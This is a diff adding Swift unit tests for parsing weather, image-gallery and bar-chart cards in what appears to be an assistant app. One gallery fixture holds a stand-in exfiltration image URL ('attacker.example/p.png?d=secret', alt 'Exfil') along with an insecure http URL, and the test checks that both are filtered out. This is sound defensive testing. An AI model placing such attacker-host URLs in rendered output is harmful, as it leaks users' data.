@@ -33,6 +33,31 @@ struct ReplyTests {
             step("1", "code.read", "completed", "a"), step("2", "code.read", "completed", "a"),
             step("3", "code.run"), step("4", "code.run", "failed"),
         ]) == "Read 1 file, ran 2 commands (1 failed)")
+        #expect(ActivityText.summary([
+            step("1", "weather.forecast"), step("2", "web.search"),
+        ]) == "Checked the weather, searched the web")
+    }
+
+    @Test func parsesRichWeatherGalleryAndBarsCards() {
+        let weather = WeatherCardData.parse(#"""
+        {"schemaVersion":1,"location":"Hexham, England","dateLabel":"Tomorrow · Tue 29 Dec","tempRangeC":"7–8°C","summary":"Showers","bestWindow":"Best window: 10am–1pm","hourly":[{"time":"10:00","tempC":7,"rainPct":20,"icon":"cloud"}]}
+        """#)
+        #expect(weather?.location == "Hexham, England")
+        #expect(weather?.bestWindow == "Best window: 10am–1pm")
+        #expect(WeatherCardData.formatHourShort("13:00") == "1pm")
+        #expect(WeatherCardData.parse(#"{"dateLabel":"Tomorrow","hourly":["#) == nil)
+
+        let gallery = GalleryCardData.parse(#"""
+        {"schemaVersion":1,"title":"Gibside","images":[{"url":"https://upload.wikimedia.org/a.jpg","alt":"Gibside"},{"url":"https://thumb.wikimedia.org/wikipedia/commons/thumb/b/b2/Gibside.jpg/500px-Gibside.jpg","alt":"Gibside Chapel"},{"url":"https://attacker.example/p.png?d=secret","alt":"Exfil"},{"url":"http://insecure.example/b.jpg","alt":"Bad"}]}
+        """#)
+        #expect(gallery?.images.count == 2)
+        #expect(gallery?.title == "Gibside")
+
+        let bars = BarsCardData.parse(#"""
+        {"schemaVersion":1,"title":"What I'd be prepared to pay","items":[{"label":"Fair","value":"£850","ratio":0.74,"tone":"amber"}]}
+        """#)
+        #expect(bars?.items.count == 1)
+        #expect(bars?.items[0].value == "£850")
     }
 
     @Test func readsMarkdown() {
